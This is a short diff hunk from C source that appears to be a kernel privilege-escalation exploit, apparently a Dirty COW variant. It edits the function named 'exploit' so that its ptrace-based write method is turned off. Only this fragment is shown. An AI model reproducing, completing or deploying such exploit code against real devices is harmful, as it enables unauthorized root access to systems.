@@ -213,7 +213,7 @@ static void exploit(struct mem_arg *mem_arg)
 	mem_arg->stop = 0;
 	mem_arg->success = 0;
 
-	if (canwritetoselfmem(mem_arg) == -1) {
+	if (0 && canwritetoselfmem(mem_arg) == -1) {
 		LOGV("[*] using ptrace method");
 		pid=fork();
 		if(pid) {
